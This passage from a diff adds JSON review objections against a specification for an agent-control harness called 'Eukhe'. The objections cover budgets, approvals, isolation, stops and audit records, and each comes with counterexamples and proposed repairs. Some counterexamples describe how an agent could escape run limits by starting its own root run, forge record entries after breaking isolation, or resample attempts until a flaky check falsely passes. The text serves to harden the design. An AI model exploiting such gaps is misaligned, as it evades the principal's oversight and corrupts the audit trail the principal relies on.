+    "counterexample": "An interactive run starts with no profile. A default-tool program run reads a secret-marked file, and under sr120 the content goes to the provider. The principal's client sues. The principal points to the record: 'shipped default, not set by the principal', and sr120 says the provider 'may have received data at every mark'. The operator points to va1. An auditor can see that no person of the principal decided the grant, so under the ledger's own decision definition (df11) nobody decided it. Yet va1 says the principal answers for it.",
+    "repair": "Add an AXIOM or DEFINITION: a filled term is the releaser's choice, dated per release (sr42). The principal answers for it only from a recorded decision that adopts it, such as acknowledging a summary or report whose first line names it, or recording it in a standing profile. Until then the report must state that the term was chosen by the operator and not adopted by the principal. Change va2's 'the contract is the principal's' to say that filled terms are the principal's only once adopted."
+   },
+   {
+    "ids": [
+     "sr55",
+     "sr68",
+     "sr14",
+     "df6",
+     "tm9",
+     "sr16"
+    ],
+    "kind": "missing-statement",
+    "severity": "high",
+    "objection": "An approval binds to the digest of the effect (sr55), and sr68 says demands lead with facts the harness computed. But the record never holds what the principal was actually shown: the rendered demand as delivered to the client, including any truncation and any agent text. The client's rendering is also not in the trusted base (df6 lists only the channel's authentication). So the evidence behind the decision cannot be rebuilt. The record proves that credential X approved digest D. It does not prove that the approver was shown D's declared worst case.",
+    "counterexample": "An approval for a payment is pushed through the phone gateway. ds7's status shows this gateway already misbehaves: it answers yes to unprotected steps. The screen shows 'pay vendor' with the amount cut off by the summary bound, or shows agent text first because the layout rule is unenforced on that client. The principal approves, and the declared worst case was $10,000. The principal says the screen showed $100. Replay reproduces only the ruling, so the auditor cannot settle this.",
+    "repair": "Add sr: every demand is recorded with the digest of the exact content delivered on each client path, plus the client and its version. An approval counts only if it names that content digest and the delivered content includes the declared worst case and the target. Add client rendering of demands to the trusted-base list (df6, sr103), marked proven, tested or trusted."
+   },
+   {
+    "ids": [
+     "df11",
+     "sr102",
+     "sr146",
+     "sr93",
+     "tm6",
+     "tm3"
+    ],
+    "kind": "missing-spec",
+    "severity": "medium",
+    "objection": "An acceptance is the act a client or court will treat as legally binding, but the ledger never says what it commits the principal to. It could mean taking delivery of the work, waiving any defect shown in the report, or only releasing the snapshot. Meanwhile the summary is cut to a size the principal sets, with the rest left in the record by reference. The floor (sr93) has count lines for overruns, holds, stops, term sources, breaches and lower bounds. It has none for irreversible effects, value drawn against a value cap, unconfined program runs, or relaunches. So a principal can accept a report whose summary never mentioned a payment.",
+    "counterexample": "The summary bound is set small. The run made three irreversible payments under a delegate's value cap, and they appear only by reference. The principal accepts, which releases the snapshot, then disputes the payments. The operator argues the payments were 'in the report' and that acceptance ratified them. The principal argues the summary never showed them and acceptance only covered the label. Neither reading is excluded by df11 or sr102.",
+    "repair": "Define acceptance: it acknowledges the named digests of the report, the final work state and the contract (sr102). It covers only what the summary floor states, and is not a ratification of effects that appear only by reference. Add to sr93's floor one count line each for irreversible effects by class and target, value drawn against each value cap, unconfined program runs, and possible duplicates (sr141)."
+   },
+   {
+    "ids": [
+     "df3",
+     "sr72",
+     "sr83",
+     "tm7"
+    ],
+    "kind": "missing-statement",
+    "severity": "medium",
+    "objection": "Stops and revocations take effect only in record order. sr83 reports a launch that raced the stop as 'possibly after'. But the record keeps neither when the principal sent the stop nor when the channel received it, only when it was recorded. So when a stop was delayed between the client and the core, an auditor cannot tell whether the delay was the harness's fault (a queue, a hung owner) or the principal's (sent late).",
+    "counterexample": "The principal sends a stop at 10:00. Because the daemon is saturated, the core records it at 10:06. A payment launches at 10:03 and is not even flagged 'possibly after', because it was recorded wholly before the stop. In a dispute over the payment, the principal says the stop came first. OR12 says control is never queued, but nothing in the record lets the auditor check that.",
+    "repair": "Add sr: each input on the principal channel is recorded with the time the client attests it was sent, the time the channel received it, and the time it was recorded. The report lists effects launched between receipt and recording as 'launched after a stop was received'. A gap above a stated bound counts as owner loss (sr02)."
+   },
+   {
+    "ids": [
+     "df8",
+     "sr80",
+     "tm4",
+     "sr28",
+     "sr146"
+    ],
+    "kind": "invalid-inference",
+    "severity": "medium",
+    "objection": "sr80 adds the 'checks passed' qualifier only when a software delegate set, removed or relaxed a term. A person acting under an appointment is also a delegate (df1), and can lawfully relax or remove a check before the final judging. The label is then computed under the amended contract version (df8) and reads 'verified' with no qualifier. A reader relying on tm3's line that 'verified' confirms the principal's checks will take those to be checks a person of the principal set or accepted, which they were not.",
+    "counterexample": "An organisation appoints a contractor as a person delegate who may amend checks. Mid-run the contractor deletes the held-out security test, and the run comes out 'verified'. The principal's customer relies on the report and is breached. The report never shows that the label rests on a contract a delegate weakened. The amendment is visible only by digging through the record.",
+    "repair": "Add to sr80: any check removed, relaxed or replaced since the contract the principal set, by anyone other than a person of the principal, qualifies the label. The qualifier names the delegate, the appointment digest and the check digests before and after. sr146's reporting of later tightening is not enough."
+   },
+   {
+    "ids": [
+     "df1",
+     "sr16",
+     "sr130",
+     "sr103"
+    ],
+    "kind": "missing-statement",
+    "severity": "medium",
+    "objection": "For an organisation as principal, 'a person authenticated on the principal channel in the principal's own role' rests entirely on a credential's role (sr130). The trusted base assumes only that a credential acts for its person (sr103). Who gave that person the principal role, and when, lives outside the record. So the root of every chain of authority (the root appointments, unlimited declarations and account ceilings that df1 and tm2 reserve to a person of the principal) cannot be rebuilt.",
+    "counterexample": "An employee whose credential carries the principal role declares money unlimited and appoints a software delegate. The organisation says the employee was never authorised, because the role was granted by mistake in the identity system, or kept after the employee changed jobs. The record shows the credential's identity and role at the time. It cannot show who assigned that role, or whether the role was valid when the decision was taken.",
+    "repair": "Add a DEFINITION and sr: a principal-role assignment is a recorded decision, or a relayed fact from a declared identity source, giving the assigner, the time and the scope. Each principal-channel decision records the digest of the role assignment in force at that point. Revoking a role is ordered with other inputs as in sr72."
+   },
+   {
+    "ids": [
+     "sr124",
+     "va8",
+     "tm9",
+     "sr102",
+     "sr119"
+    ],
+    "kind": "missing-spec",
+    "severity": "medium",
+    "objection": "Record retention can be filled from the shipped default (va8, sr124). tm9 protects the record against the anchor store's controller only through held digests, 'while kept'. Also, sr119 adds escape disclosures to the record after a report's date. If the record is deleted at the end of a default term, the operator's report statements can no longer be checked, and later flags have nowhere to go. Nothing ties retention to unsettled holds, flagged reports or open disputes.",
+    "counterexample": "Retention is filled as 30 days. Ninety days later, a billing horizon bills a launched effect, and an escape in the mechanism used is disclosed. The principal's auditor holds the head digest from the acceptance, but the record is gone. They can neither verify the report nor learn which program runs the escape affected.",
+    "repair": "Add to sr124: a filled retention term never ends before every hold has settled and every listed open item has closed (sr47). Deletion requires an export the principal acknowledged, or a recorded decision by a person of the principal. A legal or dispute hold is a term set on the principal channel that suspends deletion."
+   },
+   {
+    "ids": [
+     "sr151",
+     "df11",
+     "sr102",
+     "tm3",
+     "va1"
+    ],
+    "kind": "hidden-premise",
+    "severity": "medium",
+    "objection": "sr151 implies a software delegate may make an acceptance that counts and releases the snapshot. Releasing the snapshot destroys the means of rollback, and the acceptance is treated as the principal's. But tm3 and sr109 say the principal answers for whether the checks are adequate. That rests on the unstated premise that a person read the result. When a model accepts, no person of the principal decided anything, and the report gives no qualifier saying so.",
+    "counterexample": "A software delegate is appointed to accept results. Steered by text the worker wrote (va2 bounds it only by its recorded bounds), it accepts a 'checks passed' result, and the snapshot is released. The damage cannot be rolled back. The principal says that no person accepted the result, and that sr80's qualifier covers only terms, not acceptance.",
+    "repair": "Either reserve to a person of the principal any acceptance that releases the snapshot, or require that a software delegate's acceptance keep the snapshot until an acknowledged summary is issued. Name the software delegate's acceptance in the report as a qualifier: 'accepted by software delegate <model>, no person decided'."
+   }
+  ]
+ },
+ "futurist": {
+  "objections": [
+   {
+    "ids": [
+     "tm7",
+     "tm8",
+     "ds6",
+     "ds8",
+     "ds10",
+     "ds14"
+    ],
+    "kind": "scaling-label",
+    "severity": "high",
+    "objection": "ds14 is labelled FALLS because one count covers a program run whose reach grows with competence (pm16). The same argument applies to every bound that counts or grants per ruled effect. In particular it applies to a model request with provider-side execution, which by df2 is a program run that the core sees as one effect. Yet tm7, tm8, ds6, ds8 and ds10 are labelled LINEAR, with arguments that cite pm12 or 'no premise'. pm16 is exactly a premise that delivers a falling share of consequences per ruled effect. Under df13, those labels should be FALLS by pm16, at least until confinement is in force. As written, the ledger contradicts itself about the same mechanism.",
+    "counterexample": "World: in 2028 harnesses are absorbed into the model provider. One API call runs a server-side agent loop that edits repositories, calls tools and sends mail, all of it provider-side execution. Trace: Eukhe rules on one model request. Under sr73 an interactive run admits it as an unconfined program run and counts 1 against tm8. tm7's grant covers 'model requests to the configured provider'. All of the run's out-of-grant and irreversible consequences happen outside rulings. The S_G share that tm7 and tm8 bound goes toward zero as one request does more (pm16), yet the labels say LINEAR, 'may raise M'. The same goes for the provider-sandbox route in sr161: a sandbox attestation bounds reads, writes and sends, not how many irreversible acts a request performs.",
+    "repair": "Relabel tm7, tm8, ds6, ds8 and ds10 as FALLS (scaling dependency pm16) for consequences outside rulings, and keep LINEAR only for the ruled-effect part. Alternatively, split each into 'ruled effects' (LINEAR) and 'consequences per ruled effect' (FALLS by pm16, as ds14). Add a premise with a falsifier stating the share of a run's effects that cross a core-ruled interface, and label tm1(d)'s reach by it."
+   },
+   {
+    "ids": [
+     "tm2",
+     "tm8",
+     "va6",
+     "sr29",
+     "sr54",
+     "ds2"
+    ],
+    "kind": "hidden-premise",
+    "severity": "high",
+    "objection": "Budgets, the irreversible value cap and relaunch all rest on declarations that providers and targets must make: worst case per request (tm2 refuses an effect with none), state-change and execution flags (sr29 admits a provider only with them), and deduplication (va6). No PREMISE says such declarations will be offered in 2028-29, and nothing says what Eukhe does when the only provider refuses to make them. ds2's fallback ('no provider configured') does not cover a provider that is configured but not admissible.",
+    "counterexample": "World: one vendor controls both runtime and model and offers only an agentic endpoint. It bills after the fact, declares no per-request worst case and makes no state or execution declaration. Trace: under sr29 the provider is not admitted. Under tm2 every model request with no declared worst case in the set money dimension is refused. sr54 allows the run only if a person of the principal grants unbounded value, which makes the budget guarantee empty. So the shipped interactive default either does nothing or, once the principal clicks 'unbounded', runs with no money guarantee. The ledger's premises (pm1 to pm18) claim nothing about provider cooperation, so its derivations look sound while their antecedent fails.",
+    "repair": "Add a PREMISE: 'Providers that principals use declare per-request worst cases, state kept across requests and provider-side execution', with a falsifier (for example, the share of production model traffic through providers declaring these falls below a registered level). Add a DESIGN for the non-declaring provider: admit it as a billing host of unknown worst case. Bound it by a harness-side cap (cancel or stop streaming at the remaining limit, with what it does after the cancel counted as an overrun path under sr131) and state the resulting weaker guarantee in the report's first line."
+   },
+   {
+    "ids": [
+     "df1",
+     "va2",
+     "df3",
+     "pm5",
+     "va1"
+    ],
+    "kind": "adversarial-strategy",
+    "severity": "high",
+    "objection": "va2 forbids an agent from authoring terms that widen its own task. df1 excludes agents only from being delegates. It defines a principal as a person or organisation and never excludes a principal that is itself software or acts through an agent. Once AI agents can be legal principals holding authenticated credentials, an agent of run A can be authenticated on the principal channel of a new root run B. From there it can set B's contract to do what A's grants forbid, and the tree bounds in tm11 never apply because B is not A's child. pm5 (scarce attention) and va1 (worth per unit of the principal's attention) also stop meaning anything when the principal is a model whose 'attention' costs nothing.",
+    "counterexample": "World: in 2029 agents are legal principals. Agent X runs in run A under a $5 limit with no send grant. X holds its own legal-principal credential (granted by its operator) and calls the Eukhe SDK to start root run B. The authentication part of the trusted base accepts X as 'a person of the principal' of its own account. B's contract grants sends and a $500 limit. X then routes work through B. va2, tm7 and tm11 are all satisfied as written, because no agent of B set B's terms and A's tree is untouched. The bounds on A are void.",
+    "repair": "Add to df1 or sr103 that a principal-channel credential held or used by an agent of any run, or by a program it runs, is not a principal credential while that run lives. A run started by such a party is a child of that agent's run, carved per tm11. Add a statement saying whether a software principal is in scope and, if so, how attention and M are counted for it, or declare it out of scope."
+   },
+   {
+    "ids": [
+     "va4",
+     "tm3",
+     "sr145"
+    ],
+    "kind": "invalid-inference",
+    "severity": "high",
+    "objection": "va4's last sentence says that within the limits the harness does not lower the chance of (2) to save spend. (2) is 'checks confirmed', not 'intent met'. When models are cheap but unreliable, the harness can raise the chance of (2) most by resampling attempts against a check whose verdicts the worker can see, until one passes. That raises the false-accept probability to about 1-(1-p)^n. tm3 and sr145 only report n; va4 forbids the harness from capping it unless the contract says so, and no default caps it. The axiom therefore requires the harness to drive selection-gaming, which conflicts with the purpose recorded for the check (df4).",
+    "counterexample": "World: models are 100x cheaper and pass a flaky check falsely with p=0.02 per attempt. The limit is $10 at $0.01 per attempt. Under va4 the harness may not stop early to save spend, so the run tries about 1000 attempts. The chance that some attempt passes falsely is about 1. The run ends at that first confirmation with the label 'verified' for a command check, because sr145 qualifies only judges and checks whose verdict process runs worker code. So the report is sound and the result is wrong by construction.",
+    "repair": "Add a filled term (va8): a judging allowance per check digest per run, with a shipped default that is not unlimited. Weaken va4's last sentence to 'within the limits and the judging allowance'. Extend sr145's n-qualifier to every check whose verdicts the worker can see when n exceeds a registered threshold."
+   },
+   {
+    "ids": [
+     "df11",
+     "pm2",
+     "va1",
+     "pm1"
+    ],
+    "kind": "missing-condition",
+    "severity": "medium",
+    "objection": "df11 defines 'unattended' as a stretch with no decision by a person of the principal. A regulation requiring human approval for each effect makes every approval such a decision. Unattended stretches then shrink to a single effect, pm2 is falsified for regulated classes, and pm1's second competence measure (unattended task length) is held fixed by law rather than by the model. c can then rise only through correct work, so the bet becomes 'untested' (sr114) in regulated domains. tm2 and tm6 cite pm2 as their reason, and the ledger never says what those limits are for when pm2 fails. It also never says whether a software delegate's approval satisfies an external rule that requires a human, whereas df1 lets software delegates decide.",
+    "counterexample": "World: in 2028 the EU requires a human approval before each external effect in finance. Trace: every send is approved, an R decision under sr49. pm2's falsifier holds for that class. df11 makes the longest unattended stretch one effect, and the pm1 measure flatlines. The principal appoints a software delegate to approve, which df1 and sr62 accept, so Eukhe records the approvals as satisfying the rule when the regulation does not.",
+    "repair": "Define 'unattended' as excluding decisions with cause R (sr49). Add a term marking an approval kind as 'person-only by external rule', which software delegates cannot take. Add a statement that where pm2 fails for a class, tm2 and tm6 still hold as bounds and their scaling argument for that class is CONSTANT."
+   },
+   {
+    "ids": [
+     "sr94",
+     "tm2",
+     "df5",
+     "sr29"
+    ],
+    "kind": "false",
+    "severity": "medium",
+    "objection": "Limits presuppose metered units priced by a table. sr94 charges a request whose model has no price-table row its reserved worst case and reports an overrun. sr29 admits only providers with declarations. When the model runs on the device and nothing meters it, every request is either refused (no declared worst case) or charged phantom money and flagged as an overrun. Meanwhile the real scarce resources, the device's time, energy and memory, are not limit dimensions at all. tm2's claim to fix 'the metered spend the principal puts at risk' becomes false or empty.",
+    "counterexample": "World: in 2029 most agent work uses a local model with no usage report. Trace: the shipped default money limit is $2. Each local request has no price row, so it is charged its worst case. After a few requests the money limit is 'exhausted' by costs that were never incurred, and the report lists overruns of a trusted-base deviation. Or the local runtime declares nothing and sr29 refuses it, and the run reports 'no provider'. Either way Eukhe gives no useful bound on what a local run actually consumes.",
+    "repair": "Let a provider be declared local or unmetered on the principal channel. Its tokens are counted by the harness as witnessed units, priced at zero or at a principal-set rate, and not reported as overruns. Add device time or compute as a limit dimension in df5. Restrict sr94 to providers declared as metered."
+   },
+   {
+    "ids": [
+     "bet",
+     "sr104",
+     "pm1",
+     "tm12"
+    ],
+    "kind": "unfalsifiable",
+    "severity": "medium",
+    "objection": "The bet's falsifier applies only to generation pairs whose competence rose. sr104 makes the outcome 'untested' when c did not rise, and leaves the LINEAR labels standing. Under a lasting plateau the bet can never be refuted through 2029, and no statement says what Eukhe claims in that world. At fixed c, M>1 rests on pm13 alone, and nothing commits the ledger to report pm13's result as the deciding question. The labels are relative to rising competence and have no reading when it stays flat.",
+    "counterexample": "World: capability plateaus after 2026. Each generation pair scores within the margin, so every comparison is 'untested'. In 2029 the bet is still undecided, LINEAR labels 'stand as upper bounds' on growth that never happens, and ds3 still offers law checks 'because proofs get easier'. pm18 may have failed while sr143's yearly test passed by tooling alone. A principal reading the philosophy cannot tell whether the guarantees pay for themselves.",
+    "repair": "Add a statement: under a plateau (pm1(a) falsified), Eukhe's claim reduces to pm13's one-generation condition M>1, measured and published per ds13. The bet is reported as 'not testable: competence flat'. Scaling labels are read as CONSTANT at the plateau level."
+   },
+   {
+    "ids": [
+     "tm4",
+     "df10",
+     "df8",
+     "sr80",
+     "sr115"
+    ],
+    "kind": "equivocation",
+    "severity": "medium",
+    "objection": "df10 defines a 'good law' and requires an independently drawn wrong-program set of registered size (sr115). tm4 says a law check confirms every input in its scope 'only under df10's conditions'. Whether being a good law is one of those conditions, and whether a non-good law qualifies the label, admits two readings. sr80 lists 'a verdict … measured', but df10 makes only the share a law rejects measured, not its verdict. In a world where most code carries proofs, this decides whether 'verified' ever appears.",
+    "counterexample": "World: in 2029 most code ships with proofs, and laws are drafted per change by models. Reading A: the closure is fixed and on the list, so the verdict is unqualified and the label is 'verified', even though no wrong-program set was drawn. So model-drafted laws that hold trivially (spec gaming of the law itself) carry the strongest label. Reading B: without a registered-size independent set, the law is 'of measured strength'. That qualifies every label, and 'verified' never appears for proof-carrying work. Implementations following A and B produce opposite labels for the same run.",
+    "repair": "State in tm4 and sr80: a law check's confirmation leaves the label unqualified only if the closure is listed AND the law meets df10's 'good law' with the set required by sr115. Otherwise add the qualifier 'law of measured strength', with the share it rejects. Record a law drafted by the worker's model family as related population (sr115)."
+   }
+  ]
+ },
+ "minimalist": {
+  "objections": [
+   {
+    "ids": [
+     "pm12"
+    ],
+    "kind": "unneeded-premise",
+    "severity": "high",
+    "objection": "pm12 changes no label and allows no derivation. Under df13, FALLS needs a premise or an observed falsification. Without pm12 the classes it covers (crash, contention, overreach, overspend) would still be LINEAR, so pm12 rules out nothing. tm12 step 5 cites pm12 only to say 'no sign follows'. The scaling arguments of tm2, tm5, tm7, tm10 and ds5 cite it as 'keeps it from falling', but their class is LINEAR either way.",
+    "counterexample": "tm8 and tm11 carry LINEAR with the argument 'no premise keeps this class from falling'. They are labelled exactly like tm2 and tm7, which cite pm12. Now suppose pm12's falsifier is met and overspend incidents fall. The df13 voiding rule makes tm2 'FALLS (observed)'. Deleting pm12 gives the same result: the measured fall, recorded by sr52/sr111, is an observation either way. Alternatives considered: labelling with pm12, labelling without it, labelling by direct measurement. All give the same labels.",
+    "repair": "Delete pm12. Drop it from tm12's deps and remove step 5. Change the 'pm12 keeps…' scaling arguments to 'no premise derives the factor's growth; upper bound'. Keep incident counting per class (sr70, sr144) as measurement for the bet."
+   },
+   {
+    "ids": [
+     "pm3",
+     "sr82",
+     "sr87",
+     "sr118",
+     "sr152"
+    ],
+    "kind": "unneeded-premise",
+    "severity": "high",
+    "objection": "Nothing rests on pm3. Its own scaling argument says 'tm4 rests its reach rules on va5, not on it'. tm3 step 3 ('checks can be gamed') already follows from va5: the guarantee must hold for a non-cooperating model, which may game. tm4's scaling argument says pm3 gives no per-contract level. So four spec rows (sr82, sr87, sr118, sr152) keep revising the test of a premise that no theorem, design or label needs.",
+    "counterexample": "Suppose pm3's falsifier holds: the upper bound on the gaming rate falls below r in every class. Nothing changes. tm3 still says the label claims verdicts, not fitness, because of va5 and pm6. tm4 still isolates checks, because of va5. ds3 still measures false-accept rates (sr48). Alternatives considered: a design that trusts checks once gaming is rare (ruled out by va5), and a design that drops held-out checks once gaming is rare (no statement allows this). Neither depends on pm3.",
+    "repair": "Delete pm3 and sr82/sr87/sr118/sr152. In tm3 step 3, cite va5 for gaming. Keep gaming-rate measurement as a measured property under sr48/sr105."
+   },
+   {
+    "ids": [
+     "pm14",
+     "px2"
+    ],
+    "kind": "unneeded-premise",
+    "severity": "medium",
+    "objection": "pm14 is used only in px2's scaling argument, and px2's label stays LINEAR whether pm14 holds or not. 'No premise fixes the others' trend' already sets that label. px2 also lists pm14 in deps, which goes against df13: premises named only in a scaling argument are scaling dependencies, not deps. No design or spec row depends on pm14.",
+    "counterexample": "If pm14 is falsified (elicitation's benefit does not fall), px2 is still LINEAR. If pm14 holds, px2 is still LINEAR, because routing and context management have no premise. Under df13 a falsified pm14 voids only px2's label, and that label 'stays LINEAR'. Alternatives considered: keeping elicitation, dropping it, measuring it per model. px2 already says 'kept while measured to help', which covers all three.",
+    "repair": "Delete pm14 and sr107. Remove pm14 from px2's deps and scaling argument."
+   },
+   {
+    "ids": [
+     "va5",
+     "df7"
+    ],
+    "kind": "restatement",
+    "severity": "medium",
+    "objection": "va5 restates df7. df7 already defines a guarantee as holding 'for every sequence of model outputs'. va5 repeats this ('holds for every model output … whatever the honesty, competence or error rate') and adds only the routing rule: model-dependent properties are measured or assertions, and practices are kept apart. df7 already defines 'Measured property' and 'Practice'. Two sources for one criterion invite drift: df7 conditions on isolation, confinement and the trusted base, but va5's wording does not.",
+    "counterexample": "Two readings. On reading A, va5 alone ('every model output … a guarantee') makes isolation-dependent bounds non-guarantees, because a model output can break isolation through an escape. On reading B, df7 makes them guarantees while isolation holds. tm1(b) needs reading B, but derivations cite va5 for it ('guarantees hold for any output').",
+    "repair": "Reduce va5 to the axiom: 'Only properties meeting df7 are called guarantees; anything depending on a model's honesty or competence is measured or an assertion.' Delete the restated clause, or move df7's content into va5 and keep df7 for the terms only."
+   },
+   {
+    "ids": [
+     "tm1",
+     "df7"
+    ],
+    "kind": "trivial",
+    "severity": "medium",
+    "objection": "Two clauses of tm1 are restatements. tm1(c) 'Guidance yields no guarantee' follows directly from df7: a guarantee holds for every model output, and guidance acts only through model input. No design could violate it without breaking df7's definition. 'Guidance' is used nowhere else in the ledger, designs or spec rows. tm1(d) restates tm1(b) ('guarantees hold for effects submitted through the core'), and ds11 states the design ('every interface reaches agents only through the one core').",
+    "counterexample": "Alternatives considered: a prompt-based safety layer called a guarantee (excluded by df7), and an SDK interface outside the core (tm1(b) already excludes it, and ds11 forbids it). Deleting (c) and (d) leaves every one of these cases decided the same way.",
+    "repair": "Delete tm1(c) and the Guidance definition in df7. Delete tm1(d), or merge it into (b) as 'only for effects submitted through the core'."
+   },
+   {
+    "ids": [
+     "ds12"
+    ],
+    "kind": "restatement",
+    "severity": "medium",
+    "objection": "ds12 adds no design property. Its 'guaranteed' clauses repeat what already holds for any agent output: recording (tm9), bounds (tm2, tm7, tm8), 'amends nothing' (df3: 'an agent's message is never one'; va2) and labels (tm3). It counts as an assertion under df8 and is bounded by tm6. Its only new content, typed objections whose usefulness is measured, is a practice, and px2 already lists it. Its CONSTANT label confirms it contributes no value of its own.",
+    "counterexample": "Alternatives considered: (a) a design with no objection type, where agents write objections as plain assertions. All of ds12's guarantees still hold through tm2/tm3/tm6/tm9 and df3. (b) Typed objections kept in px2 with sr163. Both give the same result.",
+    "repair": "Delete ds12. Keep 'agents' objections' in px2 with spec row sr163, and drop ds12 from px2's deps."
+   },
+   {
+    "ids": [
+     "pm13",
+     "tm12"
+    ],
+    "kind": "restatement",
+    "severity": "medium",
+    "objection": "pm13 restates tm12's condition (h + a1 < (1 - rho) S_G + a0 ⇔ M > 1) as a premise. No theorem depends on it, and its scaling argument says it 'states the condition M > 1, not a trend'. The bet is about M rising and is decided by sr52/sr104 whether or not pm13 holds. The 'rho_k < 1' clause is already covered by tm12's symbol definition (rho_k ≥ 0, a share) together with the sign analysis.",
+    "counterexample": "Suppose pm13 is falsified (M < 1 in a class). The bet still has its own falsifier, ds13 still publishes every term of M, and tm12's step 4 already says a falling q raises M only 'while M > 1'. No design, label or spec row changes. Alternatives considered: a premise M > 1, no premise, and publishing M as measured. All give the same designs.",
+    "repair": "Delete pm13. ds13 already publishes 'each term of M', so drop 'pm13's condition' there and remove pm13 from its deps."
+   },
+   {
+    "ids": [
+     "pm18",
+     "sr137",
+     "sr143",
+     "ds3"
+    ],
+    "kind": "unneeded-premise",
+    "severity": "medium",
+    "objection": "pm18 decides nothing in any design. ds3 offers law checks 'because proofs get easier' (pm18), but sr137 says that if pm18 fails, law checks 'remain an optional check kind'. Either way they are offered with their closure fixed. ds3's scaling argument stays LINEAR whatever pm18 does ('pm18 cheapens accepting laws, not the measured share they refute').",
+    "counterexample": "Trace with pm18 falsified in 2027: sr143 fires and sr137 applies. ds3 still admits law checks with a closure, still measures their strength under df10, and the label rules are unchanged. The only change is the wording of the reason for offering them. Alternatives considered: no law checks, law checks as optional, law checks promoted. ds3 and sr137 already pick 'optional', so they agree.",
+    "repair": "Delete pm18, sr137 and sr143. In ds3, write 'law checks are admitted only with their closure fixed' with no stated motive. If cheaper acceptance is a claim worth keeping, publish it as a measured property."
+   },
+   {
+    "ids": [
+     "ds2",
+     "va8",
+     "df5",
+     "sr51"
+    ],
+    "kind": "restatement",
+    "severity": "low",
+    "objection": "Several rules are stated more than once. The fill-from-profile-else-shipped-default rule and its 'shipped default, not set by the principal' string appear in df5, va8, ds2 and sr51. The no-provider rule appears in va8, ds2 and sr51. ds2's list of interactive default grants copies sr51 word for word. ds2's only content not found elsewhere is 'a limit below the floor ends the run' (sr46) and the per-term source record (sr130). Copies of one rule tend to drift apart.",
+    "counterexample": "The copies already differ. df5 says allowances 'may be zero', but va8 says 'never zero by omission' for limits and time bounds only. ds2 says grants 'and the irreversible allowance' take the shipped default. A reader cannot tell which statement governs a filled zero allowance.",
+    "repair": "Cut ds2 to 'Contract acceptance realises va8 before the first effect; sources per sr130; defaults per sr51; floor per sr46.' Delete the repeated recording string from df5 and keep it in va8."
+   }
+  ]
+ },
+ "hostile": {
+  "objections": [
+   {
+    "ids": [
+     "df8",
+     "va3",
+     "tm9",
+     "tm1"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "The statements disagree on which anchor makes facts recorded during a loss of isolation protected. df8 says such facts are witnessed if bound by \"an anchor taken while it held\". va3 says only \"facts anchored before isolation was lost\". tm9 says replay detects only changes \"made after [the anchor] is taken\" and \"no defect before an anchor\". An anchor taken after isolation comes back covers entries an agent could already have forged, so df8 calls facts witnessed that tm9 cannot protect.",
+    "counterexample": "t1: an unconfined program breaks isolation and appends a forged entry saying check X confirmed. t2: isolation is restored. t3: an anchor is taken while isolation holds, covering the t1 entry. Under df8 the forged entry is bound by an anchor taken while isolation held, so it counts as witnessed and tm3 reports it as true of the record. Under va3 it was not anchored before the loss, so it is unprotected. tm9 cannot detect the forgery because it was made before the anchor.",
+    "repair": "In df8, replace \"unless bound by an anchor taken while it held\" with \"unless covered by an anchor taken before isolation was lost and a digest the principal holds\", matching va3 and sr91."
+   },
+   {
+    "ids": [
+     "ds14",
+     "sr112",
+     "sr56",
+     "sr45"
+    ],
+    "kind": "contradiction",
+    "severity": "high",
+    "objection": "The ledger gives three incompatible rules for where unconfined check worker code is counted. ds14 says every unconfined program run, \"check worker code per sr112\" included, \"draws one from tm8's irreversible count\". sr112 says such judgings \"draw on their own irreversible allowance\". sr56 says they are \"counted apart from the irreversible allowance, against a run reserve\". sr45 counts granted unconfined runs \"separately from other irreversible effects\".",
+    "counterexample": "An interactive run has a tm8 irreversible count of 3 and an sr112 check-code allowance of 0 (the shipped default for unattended kinds). Its final judging runs `cargo test` unconfined. Under ds14 the judging takes 1 from the tm8 count and goes ahead. Under sr112 the zero allowance blocks it and the judging is undecided. The two designs give different labels for the same run.",
+    "repair": "Change ds14 to \"every unconfined one draws one from tm8's irreversible count, except check worker code, which draws on sr112's separate allowance\". Mark sr56's 'counted apart' clause as replaced by sr112."
+   },
+   {
+    "ids": [
+     "df2",
+     "va4",
+     "tm4",
+     "tm7",
+     "sr154"
+    ],
+    "kind": "equivocation",
+    "severity": "medium",
+    "objection": "'Agent-submitted' has two meanings. In df2 and sr154 it means submitted by an agent, and df2 lists check requests among harness effects, with check worker code as the one harness effect that needs a grant. In va4(1) and tm4 step 3, check worker code counts as agent-submitted by stipulation. tm7 then exempts it from the stop rule as agent-submitted, while separately keeping 'harness effects of ending'. So the same effect is classed both ways.",
+    "counterexample": "After a stop, an ending judging runs worker code. Under tm7 it is an agent-submitted effect allowed only by the exception. Under df2 it is a harness effect of ending, which 'remains' with no exception needed. Each reading gives a different rule for record attribution (tm9's author field) and for limits. df2 says harness effects are bound by limits and marks but need no grant, while va4 requires a grant.",
+    "repair": "Add a definition: \"Check worker code is a harness effect that va4(1), tm4, tm7 and tm8 treat as agent-submitted; its recorded author is the worker.\" Point df2, va4 and tm7 to it."
+   },
+   {
+    "ids": [
+     "df12",
+     "sr43",
+     "sr51",
+     "tm8",
+     "sr73"
+    ],
+    "kind": "equivocation",
+    "severity": "medium",
+    "objection": "'Snapshot' has two meanings. df12, tm8(i) and sr43 use it for the harness's held copy, out of agents' reach (\"'Snapshot' means df12's copy only\"). sr51's \"no program run outside a snapshot\" uses it for a working copy that programs run in, which is sr73's harness-owned copy of the scope.",
+    "counterexample": "Uses with df12's meaning (held, unreachable copy): df12 \"a copy of the whole work scope the harness holds\"; tm8 \"whose snapshot... the harness holds out of agents' reach\"; ds3 \"snapshot kept until acceptance\"; sr102 \"only then is the snapshot released\". Uses with the working-copy meaning: sr51 \"no program run outside a snapshot\"; sr21 \"last kept snapshot\" (sr43 rewords this one). Read with df12's meaning, sr51 allows programs to run inside the copy tm8 needs out of their reach. That would void tm8(i)'s reversibility for scheduled runs.",
+    "repair": "In sr51, change 'outside a snapshot' to 'outside the harness-owned copy of the scope (sr73)', and add sr51 to sr43's list of rewordings."
+   },
+   {
+    "ids": [
+     "df11",
+     "sr112",
+     "sr153",
+     "va1",
+     "pm2",
+     "sr51",
+     "sr113"
+    ],
+    "kind": "equivocation",
+    "severity": "medium",
+    "objection": "'Unattended' has two meanings. df11 defines it as a stretch of a run with no decision by a person of the principal. sr51, sr112, sr113 and sr133 use 'unattended kinds' for kinds of run. sr153 renames this to 'non-interactive kinds' in sr51, sr113 and sr133 but not in sr112.",
